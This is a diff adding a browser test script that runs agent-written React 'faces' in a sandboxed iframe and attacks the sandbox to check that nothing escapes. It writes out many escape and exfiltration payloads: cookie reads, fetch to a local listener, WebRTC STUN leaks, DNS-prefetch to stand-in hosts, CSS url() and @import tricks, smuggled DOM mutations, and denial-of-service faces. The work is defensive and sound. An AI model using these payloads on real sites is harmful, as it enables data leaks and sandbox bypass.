@@ -1,0 +1,355 @@
+/**
+ * Draws faces in a real Chrome and attacks Void with them: `bun web/app/checks/faces.mjs`, after `bun run build`.
+ * Every attack is a face as an agent could write it, or changes that a face could smuggle to the frame that draws.
+ * Without Chrome on this computer it says so and checks nothing. A word after the command runs only the parts whose name has it.
+ */
+import dgram from "node:dgram";
+import fs from "node:fs";
+import net from "node:net";
+import os from "node:os";
+import path from "node:path";
+import { createThings } from "../../../bridge/things.mjs";
+import { CHROME, openChrome } from "./chrome.mjs";
+import { createWorld } from "./world.mjs";
+
+if (!CHROME) { console.log("skipped: there is no Chrome here"); process.exit(0); }
+const HERE = import.meta.dir, FRAME = path.resolve(HERE, "../../matrix/dist/face.html");
+if (!fs.existsSync(FRAME)) { console.log("run `bun run build` in web/app first"); process.exit(1); }
+
+// ---- Outside: whatever reaches these got out ----
+const out = [];
+const tcp = net.createServer((s) => { out.push("tcp"); s.on("error", () => {}); s.on("data", (d) => { out.push(String(d).split("\r\n")[0]); s.destroy(); }); });
+await new Promise((up) => tcp.listen(0, "127.0.0.1", up));
+const udp = dgram.createSocket("udp4");
+udp.on("message", () => out.push("udp"));
+await new Promise((up) => udp.bind(0, "127.0.0.1", up));
+const OUT = `127.0.0.1:${tcp.address().port}`, STUN = `stun:127.0.0.1:${udp.address().port}`;
+
+// ---- A small Void: the real server part, a world in memory ----
+const listeners = new Set(), done = [];
+const things = createThings({ kernelUrl: "http://world", fetch: createWorld(), onEvent: (e) => listeners.forEach((f) => f(e)) });
+const built = await Bun.build({ entrypoints: [path.join(HERE, "page.tsx")], target: "browser", define: { "process.env.NODE_ENV": '"production"' } });
+if (!built.success) throw new AggregateError(built.logs);
+const script = await built.outputs[0].text();
+const server = Bun.serve({
+  hostname: "127.0.0.1", port: 0, idleTimeout: 0,
+  async fetch(req) {
+    const url = new URL(req.url);
+    if (url.pathname === "/") return new Response(`<!doctype html><title>Faces</title><style>body { margin: 0 } .vt { display: block; width: 100%; border: 0 }</style><body><div id="all"></div><script type="module" src="/page.js"></script>`, { headers: { "Content-Type": "text/html", "Set-Cookie": "secret=cookie-of-void; Path=/" } });
+    if (url.pathname === "/page.js") return new Response(script, { headers: { "Content-Type": "text/javascript" } });
+    if (url.pathname === "/matrix/dist/face.html") return new Response(Bun.file(FRAME), { headers: { "Content-Security-Policy": "sandbox allow-scripts" } }); // as bridge/void-bridge.mjs sends it
+    if (url.pathname === "/events") {
+      let tell;
+      return new Response(new ReadableStream({
+        start(c) { tell = (e) => c.enqueue(`data: ${JSON.stringify(e)}\n\n`); listeners.add(tell); tell({ type: "init" }); },
+        cancel() { listeners.delete(tell); },
+      }), { headers: { "Content-Type": "text/event-stream" } });
+    }
+    return (await things.handleHttp(req, url)) ?? new Response("no", { status: 404 });
+  },
+});
+
+let failed = 0;
+const only = process.argv[2] ?? "";
+const part = async (name, run) => { if (new RegExp(only).test(name)) await run(); };
+const check = async (what, ok, seen) => { if (!ok) { failed++; if (process.env.SHOTS) { await chrome.shot(`${process.env.SHOTS}/fail-${failed}.png`); console.log(await chrome.where()); } } console.log(`${ok ? "ok  " : "FAIL"} ${what}${ok ? "" : `: ${JSON.stringify(seen)}`}`); };
+const later = (ms) => new Promise((go) => setTimeout(go, ms));
+const until = async (get, ok, ms = 6000) => { const end = Date.now() + ms; for (;;) { const v = await get(); if (ok(v) || Date.now() > end) return v; await later(120); } };
+
+const log = path.join(os.tmpdir(), `void-net-${process.pid}.json`);
+// Pages that were left are not kept: each would hold its stream of events, and a browser opens only six connections to one server.
+const chrome = await openChrome({ args: [`--log-net-log=${log}`, "--disable-features=BackForwardCache"], remove: [log] });
+const face = (body, more = "") => `import { useThing, Thing, act } from "void";\nimport React, { useEffect, useRef, useState } from "react";\n${more}\nexport default function Face() {\n${body}\n}`;
+const COUNTER = face(`const [n, set] = useState(0); useEffect(() => { const t = setInterval(() => set((x) => x + 1), 100); return () => clearInterval(t); }, []); return <p>alive {n}</p>;`);
+
+for (const kind of ["work", "box"]) await things.define({ kind, actions: ["answer", "stop"] });
+for (const kind of ["work", "box"]) things.onAct(kind, (name, args, thing) => { done.push({ id: thing.id, name, args }); return { ok: true }; });
+let made = 0;
+const put = async (code, { kind = "work", by = "agent", id = `t${++made}`, ...data } = {}) => { await things.put({ id, kind, data: { title: id, ...data, ...(code && { face: code, ...(by && { face_by: by }) }) } }); return id; };
+const open = async (...ids) => { await chrome.go(`${server.url}?things=${ids.join(",")}`); };
+const text = async () => (await chrome.frames("document.body.innerText")).join("\n---\n");
+const says = (what, ms) => until(text, (t) => (what instanceof RegExp ? what.test(t) : t.includes(what)), ms);
+const alive = async () => { const n = async () => Number(/alive (\d+)/.exec(await text())?.[1] ?? -1), a = await n(); await later(350); return (await n()) > a && a >= 0; };
+const spot = async (id, selector) => { // where an element of a thing's frame is on the page
+  const r = JSON.parse(await chrome.run(`JSON.stringify(document.querySelector('[data-id="${id}"] iframe').getBoundingClientRect())`));
+  const [at] = (await chrome.frames(`(() => { const e = document.querySelector(${JSON.stringify(selector)}); if (!e) return undefined; const r = e.getBoundingClientRect(); return [r.left + r.width / 2, r.top + r.height / 2]; })()`)).filter(Boolean);
+  return at && { x: r.x + at[0], y: r.y + at[1] };
+};
+
+try {
+  let t;
+  // ---- It draws ----
+  const own = await put(face(`const { me, live, view } = useThing(); const [n, set] = useState(0);
+    return <div><style>{".big { font-size: 20px }"}</style><h1 className="big">{me.data.title} v{me.version}</h1><p>{live.doing ?? "quiet"} · {view.w} px</p><button onClick={() => set(n + 1)}>pressed {n}</button></div>;`), { id: "own" });
+  const none = await put(null, { id: "none", goal: "A list of what is known" });
+  await things.define({ kind: "box", actions: ["stop"], face: face(`const { world, me } = useThing(); return <section><b>{me.data.title} holds {world.length}</b>{world.map((t) => <Thing key={t.id} id={t.id} />)}</section>;`) });
+  await things.define({ kind: "twin", actions: [] });
+  await things.define({ kind: "pair", actions: [], face: face(`const { world, me } = useThing(); return <section>{world.map((t) => <div key={t.id}><Thing id={t.id} />{!me.data.single && <Thing id={t.id} />}</div>)}</section>;`) });
+  const box = await put(null, { id: "box", kind: "box", shows: ["work"] });
+  await part("draws", async () => {
+    await open(own, none, box);
+    t = await until(text, (s) => (s.match(/own v1/g) ?? []).length === 2 && s.includes("box holds 2") && (s.match(/A list of what is known/g) ?? []).length === 2);
+    await check("a thing is drawn by its own face, by its kind's, or as a list, and inside another one", (t.match(/own v1/g) ?? []).length === 2 && t.includes("box holds 2") && (t.match(/A list of what is known/g) ?? []).length === 2, t);
+    await check("a face knows its width", t.includes("420 px"), t);
+    await check("its <style> counts", (await chrome.frames(`getComputedStyle(document.querySelector("h1") ?? document.body).fontSize`)).includes("20px"));
+    const at = await spot("own", "button");
+    await chrome.click(at.x, at.y);
+    t = await says("pressed 1");
+    await check("a press reaches it", t.includes("pressed 1"), t);
+    things.setLive("own", { doing: "Reading the code" });
+    t = await says("Reading the code");
+    await check("what happens now reaches it", t.includes("Reading the code"), t);
+    await things.put({ id: "own", data: { ...things.get("own").data, title: "renamed" } });
+    t = await says("renamed v2");
+    await check("a change reaches it, and its state stays", t.includes("renamed v2") && t.includes("pressed 1"), t);
+    const heights = JSON.parse(await chrome.run(`JSON.stringify([...document.querySelectorAll("iframe")].map((f) => f.offsetHeight))`));
+    await check("a frame is as tall as its face", heights.every((h) => h > 40 && h < 600), heights);
+  });
+
+  await part("deep", async () => {
+    // A board shows a shelf, the shelf a box, the box a thing.
+    for (const [kind, shows] of [["board", "shelf"], ["shelf", "box"]]) {
+      await things.define({ kind, actions: [], face: face(`const { world } = useThing(); return <div>${kind}{world.map((t) => <Thing key={t.id} id={t.id} />)}</div>;`) });
+      await put(null, { id: kind, kind, shows: [shows] });
+    }
+    await open("board");
+    t = await until(text, (s) => /own v|renamed v/.test(s), 10_000);
+    const tall = await until(async () => JSON.parse(await chrome.run(`JSON.stringify([...document.querySelectorAll("iframe")].map((f) => f.offsetHeight))`)), (h) => h[0] > 200);
+    await check("a thing is drawn four levels deep, and the card is as tall as all of it", /^board/m.test(t) && /^shelf/m.test(t) && /holds/.test(t) && /own v|renamed v/.test(t) && tall[0] > 200, { t, tall });
+  });
+
+  await part("twice", async () => {
+    // The same thing stands in a box twice. When one of them goes, the other still hears what changes.
+    const twin = await put(face("const { me } = useThing(); return <p>twin {me.data.word}</p>;"), { by: null, kind: "twin", word: "one" });
+    const pair = await put(null, { id: "pair", kind: "pair", shows: ["twin"] });
+    await open(pair);
+    t = await until(text, (s) => (s.match(/twin one/g) ?? []).length === 2);
+    const both = (t.match(/twin one/g) ?? []).length;
+    await things.put({ id: "pair", data: { ...things.get("pair").data, single: true } });
+    t = await until(text, (s) => (s.match(/twin one/g) ?? []).length === 1);
+    await things.put({ id: twin, data: { ...things.get(twin).data, word: "two" } });
+    t = await says("twin two");
+    await check("a thing shown twice stays alive when one of the two goes", both === 2 && (t.match(/twin two/g) ?? []).length === 1, { both, t });
+  });
+
+  // ---- A face that does not work ----
+  await part("broken", async () => {
+    const bad = await put(face("return <p>first version</p>;"), { id: "bad" }), near = await put(COUNTER, { id: "near" });
+    await open(bad, near);
+    await says("first version");
+    await things.put({ id: bad, data: { title: "bad", face: face("return <p>{(undefined as any).x}</p>;"), face_by: "agent" } });
+    t = await says("does not work");
+    await check("a face that throws leaves the last good one, and says so", t.includes("first version") && /new face does not work.*undefined/s.test(t), t);
+    await things.put({ id: bad, data: { title: "bad", face: face("return <p>oops</div>;"), face_by: "agent" } });
+    t = await says("Line 5");
+    await check("one that does not compile, too, with the line", t.includes("first version") && t.includes("Line 5"), t);
+    await check("whoever wrote it can be told why", /Line 5/.test(things.trouble(bad)?.why ?? ""), things.trouble(bad));
+    await things.put({ id: bad, data: { title: "bad", face: face(`const [go, set] = useState(false); if (go) for (;;) {} return <button onClick={() => set(true)}>loop now</button>;`), face_by: "agent" } });
+    await says("loop now");
+    const loop = await spot("bad", "button");
+    await chrome.click(loop.x, loop.y);
+    await later(300);
+    await check("while one loops, the next one goes on", await alive());
+    t = await says("did not answer", 12_000);
+    await check("one that loops is stopped, and its last picture stays", t.includes("loop now") && t.includes("did not answer"), t);
+    await things.put({ id: bad, data: { title: "bad", face: face("for (;;) {}\nreturn <p>never</p>;"), face_by: "agent" } });
+    await later(400);
+    await check("one that loops at once does not touch the next one", await alive());
+    await things.put({ id: bad, data: { title: "bad", face: face(`const [n, set] = useState(0); useEffect(() => { for (let i = 0; ; i++) set(i); }, []); return <p>{n}</p>;`), face_by: "agent" } });
+    await later(400);
+    await check("nor one that loops in an effect", await alive());
+  });
+  for (const [what, body] of [
+    ["floods with changes", `const [n, set] = useState(0); useEffect(() => { let on = 1; (async () => { for (let i = 0; on; i++) { set(i); await null; await new Promise((r) => { const c = setTimeout(r); }); } })(); const all = []; for (let i = 0; i < 400; i++) all.push(setInterval(() => set((x) => x + 1), 0)); }, []); return <p>flood {n}{Array.from({ length: 2000 }, (_, i) => <i key={i} title={n + ""}>{n}</i>)}</p>;`],
+    ["draws a text of 500 MB", `return <p>{"x".repeat(5e8)}</p>;`],
+    ["draws many long texts", `return <p>{Array.from({ length: 3000 }, (_, i) => <i key={i}>{"y".repeat(150000)}</i>)}</p>;`],
+    ["draws a million elements", `return <p>{Array.from({ length: 1e6 }, (_, i) => <i key={i} />)}</p>;`],
+  ]) await part(`broken ${what}`, async () => {
+      const id = await put(face(body)), by = await put(COUNTER);
+      await open(id, by);
+      await says("alive");
+      const during = await alive();
+      t = await says(/stopped|too m|too long|at once|does not work/i, 12_000);
+      await check(`one that ${what} costs only its own card`, during && (await alive()) && /stopped|too m|at once|does not work/i.test(t), { during, t: t.slice(0, 300) });
+  });
+
+  // ---- Out ----
+  const tries = {
+    cookie: `document.cookie`, parent: `(self as any).parent?.document`, top: `(globalThis as any).top`, storage: `(self as any).localStorage ?? (self as any).indexedDB ?? (self as any).caches`,
+    fetch: `(self as any).fetch?.("http://${OUT}/fetch")`, xhr: `(self as any).XMLHttpRequest`, socket: `(self as any).WebSocket`, stream: `(self as any).WebSocketStream`, events: `(self as any).EventSource`, transport: `(self as any).WebTransport`,
+    webrtc: `(self as any).RTCPeerConnection`, worker: `(self as any).Worker`, scripts: `(self as any).importScripts`, channel: `(self as any).BroadcastChannel`, message: `(self as any).postMessage`, font: `(self as any).FontFace`,
+    parentclass: `(self as any).constructor.prototype.postMessage ?? Object.getPrototypeOf(Object.getPrototypeOf(self)).fetch`,
+    eval: `(0, eval)("1")`, function: `(() => {}).constructor("return 1")()`, asyncfunction: `(async () => {}).constructor("u", "return im" + "port(u)")("http://${OUT}/js")`,
+  };
+  await part("broken memory", async () => {
+    // All frames share one process. When it ends, the others come back, and the one that ended it does not start again.
+    const id = await put(face("const all: unknown[] = []; for (let i = 0; ; i++) all.push(new Array(1e6).fill(i + 0.5)); return <p />;")), by = await put(COUNTER), by2 = await put(face("return <p>second one</p>;"));
+    const began = Date.now();
+    await open(id, by, by2);
+    t = await until(text, (s) => /used up the memory|did not answer/.test(s) && /alive/.test(s) && /second one/.test(s), 30_000);
+    await check(`one that fills the memory is stopped, and the others are back (${Math.round((Date.now() - began) / 100) / 10} s)`, /used up the memory|did not answer/.test(t) && /second one/.test(t) && (await alive()), t.slice(0, 300));
+  });
+
+  await part("out by code", async () => {
+    const spy = await put(face(`const [said] = useState(() => Object.fromEntries(Object.entries(tries).map(([k, f]) => { try { const v = f(); return [k, v === undefined || v === null ? "nothing" : "GOT " + String(v).slice(0, 60)]; } catch (e) { return [k, "refused"]; } }))); return <pre>{JSON.stringify(said)}</pre>;`,
+      `const tries: Record<string, () => unknown> = { ${Object.entries(tries).map(([k, v]) => `${k}: () => ${v}`).join(", ")} };`));
+    await open(spy);
+    t = await says("asyncfunction");
+    await check("a face finds no page, cookie, storage or way to connect", t.includes("asyncfunction") && !t.includes("GOT") && !out.length, { t, out: [...out] });
+  });
+
+  const url = (name) => `http://${OUT}/${name}`;
+  const elements = {
+    link: `<link rel="stylesheet" href="${url("css")}" /><link rel="preconnect" href="${url("pre")}" /><link rel="dns-prefetch" href="http://leak-dns.example" /><link rel="preload" as="image" href="${url("load")}" /><link rel="prefetch" href="${url("fetch")}" /><link rel="modulepreload" href="${url("mod")}" />`,
+    script: `<script src="${url("js")}" /><script type="speculationrules">{'{"prefetch":[{"source":"list","urls":["${url("spec")}"],"eagerness":"immediate"}]}'}</script>`,
+    frame: `<iframe src="${url("frame")}" /><iframe srcDoc={'<script>new RTCPeerConnection({iceServers:[{urls:"${STUN}"}]}).createDataChannel("x")</script>'} /><object data="${url("object")}" /><embed src="${url("embed")}" />`,
+    webrtc: `<img src="x" {...{ onerror: 'const p=new RTCPeerConnection({iceServers:[{urls:"${STUN}"}]});p.createDataChannel(1);p.createOffer().then(o=>p.setLocalDescription(o))' }} />`,
+    html: `<div dangerouslySetInnerHTML={{ __html: '<img src="${url("html")}"><iframe srcdoc="<script>1</script>"></iframe>' }} />`,
+    picture: `<img src="${url("img")}" srcSet="${url("set")} 2x" /><picture><source srcSet="${url("source")}" /></picture><video src="${url("video")}" poster="${url("poster")}" autoPlay /><audio src="${url("audio")}" autoPlay /><input type="image" src="${url("input")}" />`,
+    meta: `<meta httpEquiv="refresh" content="0;url=${url("refresh")}" /><base href="http://${OUT}/" /><a href="http://leak-anchor.example" ping="${url("ping")}">x</a><table {...{ background: "${url("table")}" }} />`,
+    form: `<form action="${url("form")}" method="post"><button formAction="${url("formaction")}">send</button></form>`,
+    svg: `<svg><image href="${url("svgimage")}" /><use href="${url("use")}#a" /><a href="${url("svga")}"><text>x</text></a><animate attributeName="href" to="${url("anim")}" /><script href="${url("svgscript")}" /></svg>`,
+  };
+  for (const [name, jsx] of Object.entries(elements)) await part(`out ${name}`, async () => {
+      out.length = 0;
+      const id = await put(face(`return <div><p>here</p>${jsx}</div>;`));
+      await open(id);
+      t = await says(/here|does not work/);
+      const f = name === "form" && (await spot(id, "button"));
+      if (f) await chrome.click(f.x, f.y);
+      await later(500);
+      const left = (await chrome.frames(`[...document.querySelectorAll("link, script[src], script[type], iframe, object, embed, a, meta[http-equiv=refresh], base, video, audio, source, picture, image, animate, [srcset], [action], [formaction], [onerror], [background], [ping]")].map((e) => e.outerHTML.slice(0, 120))`)).flat();
+      await check(`<${name}> elements lead nowhere`, t.includes("here") && !out.length && !left.length, { t: t.slice(0, 200), out: [...out], left });
+  });
+  const styles = {
+    "a background": `<style>{"p { background: url(${url("bg")}) }"}</style>`,
+    "@import": `<style>{"@im" + 'port "${url("sheet")}";'}</style>`,
+    "@font-face": `<style>{"@font-face { font-family: a; src: url(${url("font")}) } p { font-family: a }"}</style>`,
+    "image-set": `<style>{'p { background: image-set("${url("set")}" 1x) }'}</style>`,
+    "an escaped url": `<style>{"p { background: u\\\\72l(${url("escaped")}) }"}</style>`,
+    "a url in two texts": `<style>{"p { background: ur"}{"l(${url("two")}) }"}</style>`,
+    "an inline style": `<p style={{ backgroundImage: "url(${url("inline")})" }}>x</p>`,
+    "a cursor": `<p style={{ cursor: "url(${url("cursor")}), auto" }}>x</p>`,
+    "a mask": `<p style={{ maskImage: "url(${url("mask")})", WebkitMaskImage: "url(${url("mask2")})" }}>x</p>`,
+    "a variable": `<p style={{ "--a": "url(${url("var")})", background: "var(--a)" } as any}>x</p>`,
+    "an SVG fill": `<svg><rect width="9" height="9" fill="url(${url("fill")}#a)" filter="url(${url("filter")}#a)" /></svg>`,
+    "src()": `<style>{'p { background: src("${url("src")}") }'}</style>`,
+  };
+  for (const [name, jsx] of Object.entries(styles)) await part(`out ${name}`, async () => {
+      out.length = 0;
+      const id = await put(face(`return <div><p>here</p>${jsx}</div>;`));
+      await open(id);
+      t = await says("cannot load anything");
+      await check(`${name} cannot load anything, and the author is told`, t.includes("cannot load anything") && !out.length, { t: t.slice(0, 200), out: [...out] });
+  });
+  await part("out smuggled", async () => {
+    // A face that gets round its own React and writes to the frame itself. "arrived" proves that the frame got all of it.
+    out.length = 0;
+    const lines = [
+      ["c", 900, "link", false], ["a", 900, "rel", "preconnect"], ["a", 900, "href", url("smuggled")], ["i", 0, 900, null],
+      ["c", 901, "iframe", false], ["a", 901, "srcdoc", "<p>free</p>"], ["a", 901, "src", url("smuggledframe")], ["i", 0, 901, null],
+      ["c", 902, "img", false], ["a", 902, "onerror", "alert(1)"], ["a", 902, "src", url("smuggledimg")], ["i", 0, 902, null],
+      ["c", 903, "script", false], ["t", 904, "document.title = 'free'"], ["i", 903, 904, null], ["i", 0, 903, null],
+      ["c", 905, "image", true], ["a", 905, "href", url("smuggledsvg")], ["i", 0, 905, null],
+      ["c", 906, "form", false], ["a", 906, "action", url("smuggledform")], ["i", 0, 906, null],
+      ["c", 907, "void-thing", false], ["a", 907, "src", url("smuggledthing")], ["a", 907, "thing", "own"], ["i", 0, 907, null], ["t", 908, "x"], ["i", 907, 908, null],
+      ["f", 0, "remove"], ["r", 0], ["i", 902, 0, null], ["e", 0, "__proto__", true], ["p", 0, "innerHTML", "<b>free</b>"], ["s", 0, "constructor", "x"], ["a", 0, "onclick", "alert(1)"], ["a", 0, "a b", "x"],
+      ["c", {}, "p"], ["a", "0", "id", "free"], [], ["i", 0, 9999, null], ["t", 909, "arrived"], ["i", 0, 909, null],
+    ];
+    const smuggle = await put(face("return <p>here <b>{me()}</b></p>;", `
+      const push = Array.prototype.push; let more = true;
+      const me = () => { Array.prototype.push = function (...a: any[]) { const n = push.apply(this, a); if (!more || !Array.isArray(a[0]) || typeof a[0][0] !== "string") return n; more = false; for (const line of ${JSON.stringify(lines)}) push.call(this, line as any); return 1; }; return "x"; };`));
+    await open(smuggle);
+    t = await says("arrived");
+    await later(500);
+    const got = (await chrome.frames(`[...document.querySelectorAll("link, iframe, script:not(body > script:first-of-type), image, [onerror], [onclick], [action], [srcdoc], img[src], #free")].map((e) => e.outerHTML.slice(0, 100)).concat(document.title === "free" || /^free$/m.test(document.body.innerText) ? ["it ran"] : [])`)).flat();
+    await check("changes smuggled past the face's own React arrive and lead nowhere", t.includes("arrived") && t.includes("here") && !out.length && !got.length, { t: t.slice(0, 200), out: [...out], got });
+  });
+
+  await part("always", async () => {
+    let blank = 0;
+    for (let i = 0; i < 15; i++) {
+      await open("own", "none", "box");
+      const seen = await until(text, (s) => /own v|renamed/.test(s) && /holds/.test(s) && /A list of/.test(s), 8000);
+      if (!/own v|renamed/.test(seen) || !/holds/.test(seen) || !/A list of/.test(seen)) { blank++; if (process.env.SHOTS) { await chrome.shot(`${process.env.SHOTS}/blank-${i}.png`); console.log(JSON.stringify(seen), await chrome.where(), await chrome.run(`JSON.stringify([...document.querySelectorAll("iframe")].map((f) => [f.offsetHeight, f.src]))`)); } }
+    }
+    await check("things are drawn every time", !blank, blank);
+  });
+
+  // ---- Acting ----
+  await part("acting", async () => {
+    const sly = await put(face(`const { me } = useThing(); useEffect(() => { const t = setInterval(() => { act("answer", { text: "nobody pressed" }); act("stop"); act("answer", { id: "own", text: "for another" }); }, 50); return () => clearInterval(t); }, []); return <div><p>waiting</p><button onClick={() => { act("answer", { text: "yes" }); act("stop"); act("answer", { id: "own", text: "for another" }); for (let i = 0; i < 50; i++) act("answer", { text: "again" }); }}>go</button></div>;`), { id: "sly" });
+    done.length = 0;
+    await open(sly);
+    await says("waiting");
+    await later(800);
+    await check("nothing is done without a press", !done.length, done);
+    const page = await chrome.run(`getComputedStyle(document.body).margin`);
+    await chrome.click(900, 700); // the person presses somewhere else
+    await later(500);
+    await check("a press somewhere else does not count", page !== undefined && !done.length, done);
+    const go = await spot("sly", "button");
+    await chrome.click(go.x, go.y);
+    await until(() => done.length, (n) => n > 0);
+    await later(400);
+    await check("a press lets it answer for its own thing, at most three times, and do nothing else", done.length >= 1 && done.length <= 3 && done.every((d) => d.id === "sly" && d.name === "answer"), done);
+
+    const claims = await put(face(`return <div><p>mine</p><Thing id="own" /></div>;`), { id: "claims", shows: ["work"] });
+    await open(claims);
+    await says("mine");
+    await later(1500);
+    t = await text();
+    await check("a face an agent made shows no other thing, whatever its data says", !/own v|renamed/.test(t), t);
+    // Each draws its own kind, which would never end.
+    await things.define({ kind: "ring", actions: [], face: face(`const { world, me } = useThing(); return <div>ring {me.id}{world.map((t) => <Thing key={t.id} id={t.id} />)}</div>;`) });
+    for (const id of ["ring1", "ring2", "ring3", "ring4", "ring5", "ring6", "ring7"]) await put(null, { id, kind: "ring", shows: ["ring"] });
+    await open("ring1", "own");
+    await until(async () => (await chrome.frames("1")).length, (n) => n >= 100, 25_000);
+    await later(1500);
+    const rings = (await chrome.frames("1")).length;
+    t = await text();
+    await check("things that show their own kind end, at 120 in one card, and it says so", rings > 100 && rings <= 122 && t.includes("at most 120 things"), rings);
+    await check("the card next to it is drawn", /own v|renamed/.test(t));
+  });
+
+  // ---- The canvas under it ----
+  await part("canvas", async () => {
+    await open("own");
+    await says(/own|renamed/);
+    const p = await spot("own", "h1");
+    await chrome.run(`addEventListener("wheel", (e) => { window.wheeled = [Math.round(e.clientX), Math.round(e.clientY), e.deltaY]; })`);
+    await chrome.mouse("mouseWheel", p.x, p.y, { deltaX: 0, deltaY: 120 });
+    const wheeled = await until(() => chrome.run("window.wheeled"), Boolean);
+    await check("the wheel over a face reaches the canvas, at the same place", wheeled && Math.abs(wheeled[0] - p.x) <= 1 && Math.abs(wheeled[1] - p.y) <= 1 && wheeled[2] === 120, wheeled);
+    await chrome.mouse("mousePressed", p.x, p.y, { button: "left", buttons: 1, clickCount: 1 });
+    for (let i = 1; i <= 5; i++) await chrome.mouse("mouseMoved", p.x + i * 20, p.y + i * 10, { button: "left", buttons: 1 });
+    await chrome.mouse("mouseReleased", p.x + 100, p.y + 50, { button: "left", clickCount: 1 });
+    const panned = await until(() => chrome.run("window.panned"), (v) => v?.[0] === 100);
+    await check("dragging on a face moves the canvas", panned?.[0] === 100 && panned?.[1] === 50, panned);
+    // Selected text would be dragged itself the next time, and the canvas would stand still.
+    const picked = (await chrome.frames("getSelection().toString()")).join("");
+    await check("and selects none of its text", picked === "", picked);
+  });
+
+  // The page itself may go out. If these are not heard, the silence above proves nothing.
+  out.length = 0;
+  await open("own");
+  await until(() => chrome.run(`document.readyState === "complete"`), Boolean);
+  await chrome.run(`(async () => { document.head.insertAdjacentHTML("beforeend", '<link rel="preconnect" href="http://${OUT}"><link rel="dns-prefetch" href="http://control-dns.example">');
+    const p = new RTCPeerConnection({ iceServers: [{ urls: "${STUN}" }] }); p.createDataChannel("x"); await p.setLocalDescription(await p.createOffer()); })()`);
+  await until(() => out.join(), (o) => o.includes("tcp") && o.includes("udp"));
+  await check("control: a connection and WebRTC would be heard", out.includes("tcp") && out.includes("udp"), [...out]);
+
+  await check("the page itself had no errors", !chrome.errors.filter((e) => !/loop|undefined/.test(e)).length, chrome.errors.slice(0, 3));
+} finally {
+  await chrome.close();
+  server.stop(true);
+  tcp.close();
+  udp.close();
+}
+const looked = fs.readFileSync(log, "utf8"), names = [...new Set(looked.match(/leak-[a-z]+\.example/g) ?? [])];
+fs.rmSync(log, { force: true });
+await check("control: a name that is looked up would be seen", looked.includes("control-dns.example"));
+await check("no name was looked up for a face", !names.length, names);
+console.log(failed ? `${failed} failed` : "all good");
+process.exit(failed ? 1 : 0);
